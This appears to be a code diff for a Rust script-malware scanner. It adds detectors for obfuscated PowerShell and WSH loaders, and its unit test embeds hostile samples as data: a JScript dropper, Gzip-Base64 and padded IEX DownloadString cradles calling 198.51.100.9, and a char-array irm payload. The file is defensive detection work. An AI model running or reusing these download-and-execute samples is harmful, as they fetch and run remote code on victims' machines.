@@ -189,10 +189,18 @@ pub fn analyze_script_content(path: &Path, data: &[u8], out: &mut Vec<Finding>) 
         return false;
     }
 
-    // Cap text decoding at 1 MiB for speed & memory safety; handle UTF-16LE/BE BOM scripts
-    // natively executed by PowerShell & WSH (defeats UTF-16 keyword-evasion bypass).
-    let slice = &data[..data.len().min(1024 * 1024)];
-    let text = decode_script_bytes(slice);
+    // Cap decoded text at 1 MiB for speed & memory safety; for >1 MiB scripts, inspect BOTH
+    // first 512 KiB and last 512 KiB (defeats multi-megabyte comment/junk-padding tail evasion).
+    const MAX_SCRIPT_BYTES: usize = 1024 * 1024;
+    let text: std::borrow::Cow<'_, str> = if data.len() > MAX_SCRIPT_BYTES {
+        const HALF: usize = MAX_SCRIPT_BYTES / 2;
+        let head = decode_script_bytes(&data[..HALF]);
+        let tail_start = (data.len() - HALF) & !1;
+        let tail = decode_script_bytes(&data[tail_start..]);
+        std::borrow::Cow::Owned(format!("{head}\n{tail}"))
+    } else {
+        decode_script_bytes(data)
+    };
     let (deobf, raw_backticks, raw_carets) = deobfuscate_script_text(&text);
     let lower = deobf.to_ascii_lowercase();
 
@@ -223,8 +231,9 @@ pub fn analyze_script_content(path: &Path, data: &[u8], out: &mut Vec<Finding>) 
         out.push(ae_finding);
     }
 
-    // Extract & decode Base64 blobs (handles both PowerShell UTF-16LE `-enc` and UTF-8 blobs).
-    for decoded in extract_decoded_base64(&deobf) {
+    // Extract & decode Base64 blobs (handles UTF-16LE `-enc`, UTF-8, and Gzip/Deflate-packed stagers).
+    let allow_raw_deflate = lower.contains("deflatestream");
+    for decoded in extract_decoded_base64_with_opts(&deobf, allow_raw_deflate) {
         let (dec_deobf, db, dc) = deobfuscate_script_text(&decoded);
         let dec_lower = dec_deobf.to_ascii_lowercase();
         let before = out.len();
@@ -237,6 +246,29 @@ pub fn analyze_script_content(path: &Path, data: &[u8], out: &mut Vec<Finding>) 
                 "Suspicious commands concealed inside Base64-encoded payload",
             ));
             break;
+        }
+    }
+
+    // Decode Invoke-Obfuscation decimal `[int[]]/[byte[]]->[char]` array payloads and re-score.
+    if let Some(char_decoded) = extract_char_array_payload(&deobf) {
+        let (c_deobf, cb, cc) = deobfuscate_script_text(&char_decoded);
+        let c_lower = c_deobf.to_ascii_lowercase();
+        let before = out.len();
+        score_script_text(&c_lower, "[decoded-char] ", cb, cc, out);
+        if out.len() > before
+            || ["http://", "https://", "irm ", "iex", "powershell", "cmd.exe"]
+                .iter()
+                .any(|k| c_lower.contains(k))
+        {
+            out.push(
+                Finding::new(
+                    "SCRIPT.CHAR_ARRAY_OBFUSCATION",
+                    Category::ScriptHeuristic,
+                    35,
+                    "Script reconstructs command/URL from numeric [char] array",
+                )
+                .with_mitre("T1027"),
+            );
         }
     }
 
@@ -281,13 +313,14 @@ fn score_script_text(
     const EXEC_TOKENS: &[&str] = &["iex", "invoke-expression", "start-process", "wscript.shell", "shellexecute"];
     const DOWNLOAD_TOKENS: &[&str] = &[
         ".downloadstring(", ".downloadfile(", "net.webclient", "invoke-webrequest",
-        "invoke-restmethod", "irm", "bitsadmin", "certutil",
+        "invoke-restmethod", "irm", "bitsadmin", "certutil", "xmlhttp", "adodb.stream",
     ];
     const NET_CONTEXT: &[&str] = &[
-        "http://", "https://", "net.webclient", ".downloadstring(", ".downloadfile(", "urlcache", "bitsadmin",
+        "http://", "https://", "net.webclient", ".downloadstring(", ".downloadfile(", "urlcache",
+        "bitsadmin", "xmlhttp",
     ];
-    if tokens_within_window(lower, DOWNLOAD_TOKENS, EXEC_TOKENS, 400)
-        && tokens_within_window(lower, NET_CONTEXT, EXEC_TOKENS, 400)
+    if tokens_within_window(lower, DOWNLOAD_TOKENS, EXEC_TOKENS, 450)
+        && tokens_within_window(lower, NET_CONTEXT, EXEC_TOKENS, 450)
     {
         push("SCRIPT.DOWNLOAD_CRADLE", 55, "Contains remote download-and-execute cradle", Some("T1059.001"));
     } else if has_ascii_word(lower, "certutil")
@@ -296,6 +329,50 @@ fn score_script_text(
         push("SCRIPT.LOLBIN_CERTUTIL", 45, "Uses certutil -urlcache / -decode LOLBin staging technique", Some("T1105"));
     } else if has_ascii_word(lower, "mshta") && (lower.contains("http://") || lower.contains("https://")) {
         push("SCRIPT.LOLBIN_MSHTA", 50, "Uses mshta remote script execution LOLBin", Some("T1218.005"));
+    }
+
+    // 2b. WSH ActiveXObject / CreateObject dropper chain (ADODB.Stream + SaveToFile + WScript.Shell/XMLHTTP).
+    if (lower.contains("activexobject") || lower.contains("createobject"))
+        && lower.contains("adodb.stream")
+        && lower.contains("savetofile")
+        && (lower.contains("xmlhttp") || lower.contains("wscript.shell"))
+    {
+        push(
+            "SCRIPT.WSH_ACTIVEX_DROPPER",
+            40,
+            "WSH script drops binary payload via ADODB.Stream SaveToFile and ActiveX/COM host",
+            Some("T1059.007"),
+        );
+    }
+
+    // 2c. Compressed Base64 in-memory loader (GzipStream / DeflateStream + FromBase64String + exec).
+    if (lower.contains("gzipstream") || lower.contains("deflatestream"))
+        && lower.contains("frombase64string")
+        && (has_ascii_word(lower, "iex")
+            || lower.contains("invoke-expression")
+            || lower.contains("streamreader"))
+    {
+        push(
+            "SCRIPT.COMPRESSED_LOADER",
+            55,
+            "In-memory Gzip/Deflate Base64 decompression loader pattern",
+            Some("T1027.002"),
+        );
+    }
+
+    // 2d. Invoke-Obfuscation environment-variable character indexing (e.g. `$env:ComSpec[4,15,25]-join''`).
+    if (lower.contains("$env:comspec[")
+        || lower.contains("$env:public[")
+        || lower.contains("$env:windir[")
+        || lower.contains("shellid["))
+        && lower.contains("-join")
+    {
+        push(
+            "SCRIPT.ENV_CHAR_INDEX_OBF",
+            45,
+            "Environment-variable character indexing used to obfuscate command execution",
+            Some("T1027"),
+        );
     }
 
     // 3. Disabling Windows Defender / tampering with AV exclusions.
@@ -404,6 +481,12 @@ fn ext_lower(path: &Path) -> Option<String> {
 
 /// Finds Base64-like tokens (>= 24 chars) and decodes UTF-16LE (PowerShell -enc) or UTF-8 text.
 pub(crate) fn extract_decoded_base64(text: &str) -> Vec<String> {
+    extract_decoded_base64_with_opts(text, false)
+}
+
+fn extract_decoded_base64_with_opts(text: &str, try_raw_deflate: bool) -> Vec<String> {
+    use std::io::Read;
+    const MAX_INFLATE_BYTES: u64 = 256 * 1024;
     let mut results = Vec::new();
     let bytes = text.as_bytes();
     let mut i = 0;
@@ -418,15 +501,85 @@ pub(crate) fn extract_decoded_base64(text: &str) -> Vec<String> {
             if (24..=16384).contains(&len)
                 && len % 4 == 0
                 && let Some(raw) = decode_base64(&bytes[start..i])
-                && let Some(decoded_str) = bytes_to_readable_script(&raw)
             {
-                results.push(decoded_str);
+                if let Some(decoded_str) = bytes_to_readable_script(&raw) {
+                    results.push(decoded_str);
+                } else if raw.len() >= 10 && raw[0] == 0x1F && raw[1] == 0x8B {
+                    let mut out = Vec::new();
+                    if flate2::read::GzDecoder::new(raw.as_slice())
+                        .take(MAX_INFLATE_BYTES)
+                        .read_to_end(&mut out)
+                        .is_ok()
+                        && let Some(s) = bytes_to_readable_script(&out)
+                    {
+                        results.push(s);
+                    }
+                } else if try_raw_deflate && raw.len() >= 8 {
+                    let mut out = Vec::new();
+                    if flate2::read::DeflateDecoder::new(raw.as_slice())
+                        .take(MAX_INFLATE_BYTES)
+                        .read_to_end(&mut out)
+                        .is_ok()
+                        && let Some(s) = bytes_to_readable_script(&out)
+                    {
+                        results.push(s);
+                    }
+                }
             }
         } else {
             i += 1;
         }
     }
     results
+}
+
+/// Decodes comma-separated ASCII code arrays (e.g. `[int[]](105,114,109,32,...) | %{[char]$_}`).
+fn extract_char_array_payload(text: &str) -> Option<String> {
+    let lower = text.to_ascii_lowercase();
+    if !lower.contains("[char]") && !lower.contains("fromcharcode") {
+        return None;
+    }
+    let bytes = text.as_bytes();
+    let mut i = 0;
+    let mut best = String::new();
+    while i < bytes.len() {
+        if bytes[i].is_ascii_digit() {
+            let mut nums = Vec::new();
+            let mut j = i;
+            while j < bytes.len() && nums.len() < 1024 {
+                while j < bytes.len() && matches!(bytes[j], b' ' | b'\t' | b'\r' | b'\n') {
+                    j += 1;
+                }
+                let ns = j;
+                while j < bytes.len() && bytes[j].is_ascii_digit() {
+                    j += 1;
+                }
+                if j == ns {
+                    break;
+                }
+                let Ok(v) = text[ns..j].parse::<u32>() else { break };
+                if !(9..=126).contains(&v) {
+                    break;
+                }
+                nums.push(v as u8);
+                while j < bytes.len() && matches!(bytes[j], b' ' | b'\t' | b'\r' | b'\n') {
+                    j += 1;
+                }
+                if j < bytes.len() && bytes[j] == b',' {
+                    j += 1;
+                } else {
+                    break;
+                }
+            }
+            if nums.len() >= 12 && nums.len() > best.len() {
+                best = String::from_utf8_lossy(&nums).into_owned();
+            }
+            i = j.max(i + 1);
+        } else {
+            i += 1;
+        }
+    }
+    (!best.is_empty()).then_some(best)
 }
 
 fn is_b64_char(b: u8) -> bool {
@@ -513,5 +666,51 @@ mod utf16_tests {
             assert!(analyze_script_content(Path::new("lure.ps1"), sample, &mut findings));
             assert!(findings.iter().any(|f| f.rule_id == "SCRIPT.DOWNLOAD_CRADLE"));
         }
+    }
+
+    #[test]
+    fn catches_wsh_js_gzip_b64_comspec_char_and_3mb_padded_scripts() {
+        use flate2::write::GzEncoder;
+        use flate2::Compression;
+        use std::io::Write;
+
+        // 1. WSH ActiveXObject JScript dropper
+        let js = br#"var x=new ActiveXObject("MSXML2.XMLHTTP");x.open("GET","http://198.51.100.9/a.exe",false);x.send();var s=new ActiveXObject("ADODB.Stream");s.SaveToFile("C:\\Users\\Public\\a.exe",2);new ActiveXObject("WScript.Shell").Run("C:\\Users\\Public\\a.exe",0);"#;
+        let mut f1 = Vec::new();
+        assert!(analyze_script_content(Path::new("drop.js"), js, &mut f1));
+        assert!(score_findings(&f1) >= 70, "WSH JS dropper must be MALICIOUS: {f1:?}");
+
+        // 2. GzipStream + FromBase64String PowerShell stager
+        let mut enc = GzEncoder::new(Vec::new(), Compression::default());
+        enc.write_all(b"IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.9/g')").unwrap();
+        let gz = enc.finish().unwrap();
+        const B64: &[u8] = b"ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+        let mut b64 = String::new();
+        for c in gz.chunks(3) {
+            let n = ((c[0] as u32) << 16)
+                | ((*c.get(1).unwrap_or(&0) as u32) << 8)
+                | (*c.get(2).unwrap_or(&0) as u32);
+            b64.push(B64[((n >> 18) & 63) as usize] as char);
+            b64.push(B64[((n >> 12) & 63) as usize] as char);
+            b64.push(if c.len() > 1 { B64[((n >> 6) & 63) as usize] as char } else { '=' });
+            b64.push(if c.len() > 2 { B64[(n & 63) as usize] as char } else { '=' });
+        }
+        let ps_gz = format!("$s=New-Object IO.MemoryStream(,[Convert]::FromBase64String('{b64}'));$g=New-Object IO.Compression.GzipStream($s,[IO.Compression.CompressionMode]::Decompress);IEX (New-Object IO.StreamReader($g)).ReadToEnd()");
+        let mut f2 = Vec::new();
+        assert!(analyze_script_content(Path::new("gz.ps1"), ps_gz.as_bytes(), &mut f2));
+        assert!(score_findings(&f2) >= 70, "Gzip Base64 PS must be MALICIOUS: {f2:?}");
+
+        // 3. $env:ComSpec[4,15,25]-join'' + [int[]]->[char]
+        let ps_cs = br#"$p=([int[]](105,114,109,32,104,116,116,112,58,47,47,49,57,56,46,53,49,46,49,48,48,46,57,47,120)|%{[char]$_})-join'';&($env:ComSpec[4,15,25]-join'') $p"#;
+        let mut f3 = Vec::new();
+        assert!(analyze_script_content(Path::new("cs.ps1"), ps_cs, &mut f3));
+        assert!(score_findings(&f3) >= 70, "ComSpec char-array PS must be MALICIOUS: {f3:?}");
+
+        // 4. 2.2 MiB comment-padded script with cradle at tail
+        let mut big = vec![b'#'; 2_200_000];
+        big.extend_from_slice(b"\npowershell -nop -w hidden -ep bypass -c \"IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.9/t')\"");
+        let mut f4 = Vec::new();
+        assert!(analyze_script_content(Path::new("big.ps1"), &big, &mut f4));
+        assert!(score_findings(&f4) >= 70, "Padded 2.2 MiB PS tail must be MALICIOUS: {f4:?}");
     }
 }
